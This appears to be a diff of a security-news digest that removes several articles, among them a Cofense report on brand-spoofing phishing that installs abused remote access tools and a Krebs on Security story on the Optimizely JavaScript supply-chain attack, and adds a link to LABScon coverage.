-For emails that appear to come from partners, flag any request to change account numbers or payment instructions, or any unexpected link that asks you to log in, as high risk, and check the sender's actual address. Verify it directly with your usual contact through a channel you already trust, like a known phone number or portal.
-
-What technology can do to shut down BEC
-
-BEC scams are built to slip right past you. Here's where Huntress fills the gaps.
-
-Managed Identity Threat Detection and Response (ITDR) watches for identity-driven threat behavior across Microsoft 365 and Google Workspace, including session hijacking, suspicious logins, and malicious inbox and forwarding rules, backed by our 24/7 human-led, AI-centric Security Operations Center (SOC).
-
-Managed Identity Security Posture Management (ISPM) works earlier in the attack chain, closing the misconfigurations and policy drift that let attackers into mailboxes and helping enforce conditional access policies.
-
-Managed Security Awareness Training (SAT) helps your people recognize when to pause and verify a change to a payment.
-
-Figure 3: Example of BEC activity flagged by ITDR
-
-The most dangerous BEC email looks exactly like the one you were expecting. Start defending your identities against BEC today with a free trial of Huntress Managed ITDR.
-
-### [Betrayed Expectations: Malware Delivery via Common Brands](https://cofense.com/blog/betrayed-expectations-malware-delivery-via-common-brands)
-2026-11-18 · Cofense Blog
-Evidence: first-party · single source · full text
-
-> By: Jacob Malimban, Intelligence Team In the first half of 2026, Cofense Intelligence observed a 239% rise in phishing campaigns that weaponize brand names to deliver malware...
-
-By: Jacob Malimban, Intelligence Team
-
-In the first half of 2026, Cofense Intelligence observed a 239% rise in phishing campaigns that weaponize brand names to deliver malware onto corporate devices as compared to the first half of 2025. Adobe, the Social Security Administration, Docusign, the IRS, and Zoom are among the most abused. The names are familiar by design: employees who expect a routine document from a recognized sender appear more likely to click, and the borrowed credibility of those brands helps the emails slip past automated security filters. There are two primary ways that brands can be spoofed to deliver malware and abused legitimate remote access tools (RATs).
-
-The first is the initial phishing email. The brand spoofed in the email is what sets the expectation for the context of the campaign. For example, threat actors have used lures such as a refund sent by the IRS (Figure 5) and a benefits-themed document sent by the Social Security Administration (Figure 3). When a victim expects a file but does not realize the sender is malicious, they are likely to click on a phishing link.
-
-The second way a brand can be abused is through the filename. To trick victims, malware may be named “Social_Security_Administration_v02.4_EN_US.msi” (Figure 3) or “setup_Zoom.msi” (Figure 6), depending on the brand used in the phishing email. These malware files are often hosted on cloud services like Google or Amazon, which can bypass the organization’s security controls.
-
-What makes this threat category particularly difficult to manage is that the tools being delivered are not traditional malware. ConnectWise RAT, Datto RMM, SimpleHelp, and similar products are the same software that many IT departments use for legitimate remote support. Threat actors favor them precisely because standard security systems are built to trust them.
-
-Key Points
-
-In the first half of this year, 18% of all malware delivery campaigns impersonated new brands not seen before.
-
-Adobe is the most abused brand when delivering malware in the first half of 2026.
-
-The malware downloaded usually has a filename matching the phishing email branding, like “Adobe software update.msi”.
-
-Threat actors often abuse legitimate cloud services like Google or Amazon to distribute malware and bypass security controls.
-
-94% of campaigns delivering malware abuse legitimate remote access tools (RATs).
-
-Brand Campaign Volume
-
-Malware delivering campaigns increased 239% in the first half of 2026 compared to the first half of 2025.
-
-The top five brands account for around 24% of all malware delivery campaign volume in the first half of this year.
-
-Figure 1: The relative proportion of brands spoofed in the first half of 2026.
-
-In the first half of 2026, Cofense Intelligence identified brands like Adobe, Social Security Administration, Docusign, IRS, and Zoom being abused in malware delivery campaigns. Docusign and Adobe are part of normal organizational operations. These brands follow the trends first identified in 2021. Social Security Administration-spoofing and IRS-spoofing after April mark the trend of government themed phishing outside of the IRS tax season. Zoom has typically been abused to host documents with links to credential phishing pages—and rarely links to malware pages.
-
-Adobe Spoofing Campaigns Delivering Malware
-
-Adobe-spoofing phishing campaigns rank #1 by volume in the first half of 2026.
-
-Adobe-spoofing phishing emails delivering malware experienced an 18-fold increase when compared to the first half of 2025.
-
-Adobe-spoofing campaigns typically deliver ConnectWise RAT (44%), Datto RMM (16%), and GoTo RAT (7%).
-
-These software are technically legitimate remote access tools (RATs) but can be abused by threat actors to gain unauthorized administrative access.
-
-Figure 2: Adobe-spoofing website claiming a software update is necessary (ATR 415874).
-
-In credential phishing, Adobe has been used to host documents with links to malicious websites. Typically, PDFs with shortened links or QR codes obfuscate the credential phishing pages. In Adobe-spoofing campaigns delivering malware, the email usually claims a document is available to view.
-
-After clicking on the phishing link and attempting to download the document, a website opens. The malicious website typically claims that Adobe Reader is out of date, and an update is necessary to see the PDF. Installing the file will deliver a legitimate RAT controlled by the threat actor. In these Adobe software update phishing campaigns, threat actors like to abuse tools such as ConnectWise’s ScreenConnect (ConnectWise RAT) and Datto RMM to take over the victim machine. For example, Figure 2 shows one website that claims Adobe Reader is out of date and downloads malware. Indicators of compromise (IOCs) for Figure 2 are listed in Active Threat Report (ATR) 415874. ATRs contain the context for each threat actor campaign, allowing current and similar campaigns to be blocked.
-
-Social Security Administration Spoofing Campaigns Delivering Malware
-
-Social Security Administration-spoofing is the second highest by campaign volume.
-
-Campaign volume in the first half of 2025 is roughly equivalent to volume in the first half of 2026.
-
-SSA-spoofing typically delivers ConnectWise RAT (55%), SimpleHelp (12%), and Faronics Deploy (9%).
-
-Figure 3: Social Security Administration-spoofing email that bypasses email security technology to deliver ConnectWise RAT (ATR 417484).
-
-In the United States, the Social Security Administration (SSA) becomes an important consideration near retirement age (at least age 62). For eligible members of the workforce, this pension information can dictate the lifestyle one lives after employment ends. Previous campaign iterations in Q4 2024 prioritized urgency and consequences when phishing. Current SSA-spoofing emails usually claim to provide information rather than demand it. Figure 3 shows an SSA download statement phishing email, one of the scams the SSA Office of the Inspector General warns about.
-
-If the phishing link is clicked, an SSA-spoofing website typically opens, and a file download starts. The file appears similar to those in the Docusign and Adobe sections. Some files act like benefit letters or document notifications. Others require a download file to be run because “Adobe Reader is out of date”. As usual, running the file will install a threat actor-controlled legitimate RAT. The RATs most commonly installed are ConnectWise RAT and SimpleHelp. The SSA-impersonation campaign delivering ConnectWise RAT has been going on since at least 2024.
-
-Docusign Spoofing Campaigns Delivering Malware
-
-Docusign-spoofing emails increased about 250% when comparing the first half of 2026 to the first half of 2025.
-
-Docusign-spoofing campaigns typically deliver ConnectWise RAT (34%), GoTo RAT (11%), Itarian RAT (5%), or some combination of the three.
-
-Figure 4: Docusign-spoofing file is a SuperOps RMM instance abused by the threat actor (ATR 415883).
-
-Docusign is typically used by threat actors to host documents with links to redirect to malicious websites, usually Microsoft-spoofing credential phishing pages. This is because using trusted websites help bypass email security technologies, and abusing legitimate business tools helps malicious content mimic benign content. Docusign-branded emails are also useful for getting recipients to download fake documents. Downloading the fake document will deliver malware instead of the expected file.
-
-Threat actors will typically use the Docusign style for the email, the malware download website, and the filename. As seen in Figure 4, a malicious file is named like a Docusign attachment. Threat actors like to deliver legitimate RATs that they control, like ConnectWise RAT and GoTo RAT.
-
-IRS Spoofing Campaigns Delivering Malware
-
-IRS-spoofing email volume experienced a 10-fold increase when comparing the first half of 2026 to the first half of 2025.
-
-IRS-spoofing campaigns typically deliver ConnectWise RAT (50%), Tiflux RAT (13%), Splashtop (13%) or some combination of the three.
-
-Figure 5: IRS-spoofing, tax refund-themed phishing campaign delivering ConnectWise RAT (ATR 415954).
-
-In the first half of 2025, IRS-spoofing campaigns delivering malware were most prevalent before the USA tax filing date on April 15. Now in the first half of 2026, threat actors continue to use the IRS brand in phishing emails past the tax filing deadline but with many themed about late filing deadlines. Well-developed phishing lures used after April 15 include a refund that has been processed or a tax filing extension being made available. As threat actors use current topics like Elon Musk and DOGE offering an IRS tax refund, IRS-spoofing campaigns are expected to increase.
-
-As with the general rise in threat-actor abused legitimate RATs, IRS-spoofing campaigns deliver similar malware in most cases. ConnectWise RAT is once again the most popular RAT to be abused in IRS-spoofing campaigns. There is also a multi-stage campaign where Tiflux RAT is first installed, then Tiflux RAT installs Splashtop and an UltraVNC utility. In earlier group-delivered malware campaigns, the malware was primarily purpose-built for threat actors and entirely malicious. In the case of Tiflux RAT and Splashtop, both are developed by legitimate organizations for IT operations. Unfortunately, the instances of Tiflux RAT and Splashtop delivered in these campaigns are controlled by threat actors.
-
-Zoom Spoofing Campaigns Delivering Malware
-
-Zoom-spoofing emails delivering malware increased over 100% when comparing the first half of 2026 to the first half of 2025.
-
-Zoom-spoofing campaigns typically deliver ConnectWise RAT (29%), TrustConnect (14%), and Atera (7%).
-
-Figure 6: A fake Zoom website that downloads an abused RAT (ATR 416603).
-
-Legitimate Zoom links can prompt users to download the Zoom app to access the meeting. Threat actors frequently spoof Zoom and hijack this expected behavior to trick users into downloading malware instead.
-
-Zoom-spoofing phishing emails match the format of legitimate Zoom meeting emails, but the links will redirect to a malware download page instead of the legitimate Zoom site. The most prominent malware delivered is ConnectWise RAT again. TrustConnect and Atera are similar RATs abused by threat actors and delivered in Zoom-spoofing campaigns. Figure 6 shows a malicious Atera instance being downloaded from a threat actor’s website.
-
-Problems Caused by Legitimate Remote Access Tool Abuse
-
-As legitimate RATs are developed for enterprise use, abuse of these tools by threat actors may hide in plain sight.
-
-ConnectWise RAT is currently the most abused legitimate RAT, instead of NetSupport Manager RAT.
-
-When used for their intended purpose, legitimate remote access tools can reduce costs and improve efficiency. With legitimate RATs, IT professionals can easily maintain and monitor various devices across the organization without needing physical access to it. This elevated privilege becomes problematic when threat actors gain access to it.
-
-Legitimate RATs are just as capable of purpose-built malware in the hands of a threat actor. With PowerShell commands, additional malware payloads can be installed after the initial RAT infection. Threat actors have used ConnectWise RAT to deliver ransomware before.
-
-Organizations can find it hard to identify and contain legitimate RATs used by threat actors. Threat actors may even use the same RATs the organization uses, making context, continuous monitoring, and mitigative controls especially important. If the organization successfully contains one type of RAT, threat actors can easily use a different legitimate RAT for infections. In each of the brands spoofed in this report, threat actors already abuse various legitimate RATs.
-
-Conclusions
-
-This report shows five prominent brands spoofed by threat actors. Some key insights include malicious content nearly indistinguishable from legitimate brands, and the increasing abuse of legitimate remote administrative tools. These tactics by the threat actors can make it harder for both users and security analysts to determine if something is legitimate or not. Especially noteworthy are IRS-spoofing and Social Security Administration-spoofing phishing emails. IRS-spoofing emails will likely continue to increase even outside of tax filing season. Social Security Administration-spoofing emails already are not limited by a specific season.
-
-Page Break
-
-Mitigations
-
-Establish and enforce a software allowlist for remote access tools. Any remote access tool not on that list, including ConnectWise, SimpleHelp, Atera, and GoTo RAT, should be blocked from installing on corporate devices. Organizations that do not have an allowlist should at minimum block the digital certificates associated with remote access tools they do not use.
-
-Update employee security awareness training to reflect current lure themes, specifically Adobe document requests, SSA benefit notices, IRS refund emails, and Zoom meeting invitations. Employees who have been trained on real, current threats are more likely to pause before clicking. Simulation exercises should use these exact scenarios, not outdated generic examples.
-
-Blocking remote access tools and updating training are essential, but threat actors will keep finding new brands, filenames, and legitimate tools to abuse. Organizations need a way to respond quickly when a campaign reaches the inbox or an endpoint. To learn how Cofense Remediation can help your security team identify and remove these threats faster, visit https://cofense.com/pdr-platform.
-
-### [Risky Bulletin: Optimizely hijacked to deliver malware](https://risky.biz/RBNEWS635/)
-2026-11-18 · Risky Business News
-Evidence: press · single source · full text
-
-> Risky Bulletin: Optimizely hijacked to deliver malware 0:00 / 10:49 Subscribe Brought to you by Thinkst Know
-
-Risky Bulletin Podcast
-
-November 18, 2026
-
-Risky Bulletin: Optimizely hijacked to deliver malware
-
-Presented by
-
-Catalin Cimpanu
-
-News Editor
-
-Claire Aird
-
-Newsreader
-
-Hackers hijack Optimizely to deliver malware through 178 popular websites, hackers breach Japanese supercomputers, Microsoft Edge to get a Lockdown Mode, and the EU sanctions NoName057.
-
-Your browser does not support the audio element.
-
-Risky Bulletin: Optimizely hijacked to deliver malware
-
-0:00 / 10:49
-
-Subscribe
-
-Brought to you by Thinkst
-
-Know. When it Matters!
-
-Show notes
-
-Risky Bulletin: Hackers hijack Optimizely to deliver malware on 178 popular sites
-
-### [Attackers Used Optimizely to A/B Test Malware on Top Websites](https://krebsonsecurity.com/2026/11/attackers-used-optimizely-to-a-b-test-malware-on-top-websites/)
-2026-11-18 · Krebs on Security
-Evidence: press · single source · full text
-
-> At least 178 top web destinations unwittingly served a variety of malware exploits against visitors over the past 24 hours thanks to a security vulnerability involving...
-
-At least 178 top web destinations unwittingly served a variety of malware exploits against visitors over the past 24 hours thanks to a security vulnerability involving Optimizely, a company that helps websites customize user experiences and test out new features. Experts say the incident, which saw data-stealing malicious software silently injected into sites like the BBC, CNN, Equifax, Ledger and Zoom, was exacerbated by the reality that few popular websites enforce strict rules on the sources of third-party content.
-
-The Zoom.com homepage loading the malicious JavaScript file from Optimizely. Image: blog.report-uri.com. Click to enlarge.
-
-According to a blog post from the security firm Report URI, on November 16 malicious JavaScript code was served to visitors of 178 organizations through Optimizely’s platform. Report URI researcher Scott Helme wrote that the payload delivered by the malicious Javascript was rebuilt 26 times during the day, dropping a multi-purpose malware kit that could steal payment card data, cookies and screenshots, and swap any cryptocurrency payment addresses for the attacker’s.
-
-Helme noted the affected websites also served exploit code custom made to attack known vulnerabilities in older Apple iPhone and iPad devices. Known by such names as “DarkSword” and “Coruna,” these are zero-click exploit kits that chain together a half-dozen security holes to seize complete control over outdated devices and extract data.
-
-“The important lesson here is that trusted JavaScript doesn’t always remain trustworthy,” Helme wrote. “A website can be compromised through a third-party dependency without its own code or infrastructure ever being breached.”
-
-Contacted for comment, Optimizely said that on November 16, 2026 it “identified a security incident in which an unauthorized party exploited a vulnerability in the Optimizely Experimentation to add malicious JavaScript to some customer projects.”
-
-“We acted swiftly to contain the incident and have fully remediated the identified vulnerability,” reads a written statement shared by Optimizely. “These measures included blocking access to the vulnerable path, deploying a fix, removing the injected code from affected projects, ending active sessions, revoking tokens, and resetting access for affected user accounts. We have also implemented additional protections to prevent malicious code from being delivered in Cloudflare. While the incident has been fully remediated, we are working with third-party experts on a comprehensive investigation.”
-
-Many top web properties no longer fully display content unless visitors agree to let often dozens of third parties serve JavaScript, a powerful web scripting language that enables interactive content. JavaScript code is run on the user’s device, and it can read information displayed in the user’s browser and even modify a website’s appearance or content.
-
-One reason JavaScript is so heavily used is that it enables fairly precise browser fingerprinting and other ways of tracking visitors and clicks. According to the 2025 Web Almanac by HTTP Archive, the median homepage loads at least 22 JavaScript files. But as the incident with Optimizely shows, a compromise at a third-party vendor’s website can quickly snowball into a supply chain attack against downstream websites that end up serving visitors tampered and malicious JavaScript files.
-
-Zach Edwards is a researcher at Infoblox and the co-founder of the ad-tracking service DecryptAds. Edwards said Optimizely is a vendor which often collects data outside of consent flows, with their JavaScript snippets being embedded as close to the top of the page as possible to ensure that it’s one of the first things to render, which is important since the product is primarily built for A/B testing.
-
-“So to make the product work as expected, this code is setup to fire immediately on-page load, and not restrict rendering behind a consent dialog box,” he said. “This means that this supply chain attack didn’t require any clicking or consent to trigger — most of the impacted clients would immediately serve up the payload as soon as someone loaded the page, further increasing risks from this type of JavaScript snippet being compromised.”
-
-Websites can minimize the chances that a breach at a third-party content provider spirals into a supply chain attack by taking full advantage of “Content Security Policies” or CSPs, which specify the domain names that are allowed to serve third-party content. But Edwards said most websites — apart from perhaps the largest e-commerce, social media and financial platforms — don’t even bother with CSPs, or else tend to leave them overly permissive for marketing reasons.
-
-“With literally all websites which embed 3rd party JavaScript resources, if you don’t have a content security policy then if any of those partners get compromised, new domains can be injected into your website via JavaScript which won’t be stopped,” he said. “We’re in the age of JavaScript supply chain attacks and yet almost no one is talking about why content security policies were invented and how this is largely the solution for operators, even though it’s not always simple to get it initially deployed.”
-
-How broadly deployed were CSPs at the websites impacted by the Optimizely attack? According to Report URI, 68 of the sites had no CSP at all, while 50 of them had a CSP that still allowed the malware payload and the data theft. The company found only 24 of the affected sites (15 percent) had CSPs that fully blocked the malicious payload.
-
-Image: blog.report-uri.com.
-
-The overall deployment of CSPs across the Web’s busiest sites is somewhat lower — about 10 percent — according to Helme’s site crawler.ninja, which scans the top million websites daily for security issues. Helme said he hopes this incident will encourage more sites to adopt effective CSPs, noting that it could have been far worse: By Report URI’s estimates, the purveyors of this malware attack managed to steal only around $7,500 worth of virtual currency from affected users, as well as an unknown number of payment card records.
-
-Helme said he often compares the current widespread lack of CSPs to the Wild West.
-
-“Organizations are running all this code, but they don’t know what it’s doing,” Helme said in an interview with KrebsOnSecurity. “This is why we keep seeing such large scale breaches in places [where] there are no checks and rules in place on the code we’re running, so this was kind of inevitable. Once an attacker gets to the point of running code on your site, the question is what do they want to do with that and can they write the script to do it. Now with AI that’s not a problem anymore.”
-
-Internet users can control the JavaScript elements allowed to run on webpages by using simple script-blocking plugins like NoScript. But these tools have always only been effective for diehard security and privacy nerds who are willing to put up with sifting through dozens of JavaScript requests on each new website.
-
-Happily, modern ad blocking software can handily block most third-party JavaScript requests. Ten years ago, the standard security advice for end users was to install antivirus and enable a firewall. These days, your ad/script blocker is your firewall. We explored several options and approaches to blocking ads in our August 2026 story, Who’s Tracking You?
+Keep up with all the latest on LABScon here.
 
 ### [Supply chain resilience in a semiconductor-powered world](https://www.mckinsey.com/industries/semiconductors/our-insights/supply-chain-resilience-in-a-semiconductor-powered-world)
 n/d · McKinsey Insights · McKinsey
